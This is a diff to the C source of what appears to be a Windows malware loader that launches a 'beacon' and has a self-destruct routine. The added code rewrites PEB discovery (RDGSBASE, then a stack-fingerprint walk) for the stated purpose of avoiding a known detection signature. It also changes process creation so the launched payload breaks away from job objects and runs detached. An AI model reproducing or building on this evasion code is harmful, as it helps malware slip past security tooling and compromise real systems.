@@ -102,13 +102,81 @@ void selfDestruct() {
     ExitProcess(0);
 }
 
-HMODULE GetNtdllBase() {
-    PEB* peb;
-#ifdef _WIN64
-    __asm__ volatile ("movq %%gs:0x60, %0" : "=r" (peb));
-#else
-    __asm__ volatile ("movl %%fs:0x30, %0" : "=r" (peb));
+/* LZ GS-free PEB discovery (RDGSBASE first, stack-fingerprint walk fallback).
+   Avoids the deterministic `mov gs:[0x60]` PEB bootstrap signature. */
+__attribute__((used)) static const char LZ_PEB_MARKER[] = "LZ_PEB_RDGSBASE";
+#ifndef PF_RDWRFSGSBASE_AVAILABLE
+#define PF_RDWRFSGSBASE_AVAILABLE 34
 #endif
+static int lz_range_readable(const void* addr, size_t size) {
+    ULONG_PTR p = (ULONG_PTR)addr;
+    while (size) {
+        MEMORY_BASIC_INFORMATION mbi;
+        if (VirtualQuery((void*)p, &mbi, sizeof(mbi)) == 0) return 0;
+        if (mbi.State != MEM_COMMIT) return 0;
+        if (mbi.Protect & (PAGE_NOACCESS | PAGE_GUARD)) return 0;
+        ULONG_PTR end = (ULONG_PTR)mbi.BaseAddress + mbi.RegionSize;
+        if (end <= p) return 0;
+        size_t avail = (size_t)(end - p);
+        if (avail >= size) return 1;
+        size -= avail;
+        p = end;
+    }
+    return 1;
+}
+static void* lz_find_peb_gs_free(void) {
+#ifdef _WIN64
+    if (IsProcessorFeaturePresent(PF_RDWRFSGSBASE_AVAILABLE)) {
+        void* teb = NULL;
+        __asm__ __volatile__("rdgsbase %0" : "=r"(teb));
+        if (teb) {
+            void* peb = *(void**)((char*)teb + 0x60);
+            if (peb) return peb;
+        }
+    }
+    ULONG_PTR rsp = 0;
+    __asm__ __volatile__("movq %%rsp, %0" : "=r"(rsp));
+    ULONG_PTR page = rsp & ~(ULONG_PTR)0xFFF;
+    ULONG_PTR floor_addr = 0x10000;
+    ULONG_PTR lowest = page > (ULONG_PTR)0x4000000 ? page - (ULONG_PTR)0x4000000 : floor_addr;
+    while (page >= lowest && page >= floor_addr) {
+        MEMORY_BASIC_INFORMATION mbi;
+        if (VirtualQuery((void*)page, &mbi, sizeof(mbi)) == 0) break;
+        if (mbi.State != MEM_COMMIT || (mbi.Protect & (PAGE_NOACCESS | PAGE_GUARD))) {
+            ULONG_PTR base = (ULONG_PTR)mbi.BaseAddress;
+            ULONG_PTR next = base > page ? page - 0x1000 : base - 0x1000;
+            if (next >= page) break;
+            page = next;
+            continue;
+        }
+        if (lz_range_readable((void*)page, 0x68)) {
+            ULONG_PTR stack_base = *(ULONG_PTR*)(page + 0x08);
+            ULONG_PTR stack_limit = *(ULONG_PTR*)(page + 0x10);
+            ULONG_PTR self = *(ULONG_PTR*)(page + 0x30);
+            ULONG_PTR span = stack_base - stack_limit;
+            if (self == page && stack_limit < rsp && rsp <= stack_base && span >= 0x1000 && span <= 0x4000000) {
+                ULONG_PTR peb = *(ULONG_PTR*)(page + 0x60);
+                if (peb && (peb & 0xFFF) == 0 && lz_range_readable((void*)peb, 0x18)) {
+                    ULONG_PTR image = *(ULONG_PTR*)(peb + 0x10);
+                    if (image && lz_range_readable((void*)image, 2) &&
+                        ((unsigned char*)image)[0] == 'M' && ((unsigned char*)image)[1] == 'Z') {
+                        return (void*)peb;
+                    }
+                }
+            }
+        }
+        page -= 0x1000;
+    }
+    return NULL;
+#else
+    void* peb = NULL;
+    __asm__ __volatile__("movl %%fs:0x30, %0" : "=r"(peb));
+    return peb;
+#endif
+}
+
+HMODULE GetNtdllBase() {
+    PEB* peb = (PEB*)lz_find_peb_gs_free();
 
     if (!peb || !peb->Ldr) return NULL;
 
@@ -379,10 +447,18 @@ int main() {
     si.cb = sizeof(si);
 
     BOOL exec_ok = FALSE;
-    if (CreateProcessA(target_path, NULL, NULL, NULL, FALSE, 0, NULL, NULL, &si, &pi)) {
+    DWORD spawn_flags = CREATE_BREAKAWAY_FROM_JOB | DETACHED_PROCESS;
+    BOOL spawned = CreateProcessA(target_path, NULL, NULL, NULL, FALSE, spawn_flags, NULL, NULL, &si, &pi);
+    if (!spawned) {
+        spawned = CreateProcessA(target_path, NULL, NULL, NULL, FALSE, DETACHED_PROCESS, NULL, NULL, &si, &pi);
+    }
+    if (!spawned) {
+        spawned = CreateProcessA(target_path, NULL, NULL, NULL, FALSE, 0, NULL, NULL, &si, &pi);
+    }
+    if (spawned) {
         CloseHandle(pi.hThread);
         CloseHandle(pi.hProcess);
-        Sleep(2000);  // Esperar a que el beacon inicie
+        Sleep(2000);
         exec_ok = TRUE;
     }
     Sleep(3000); 
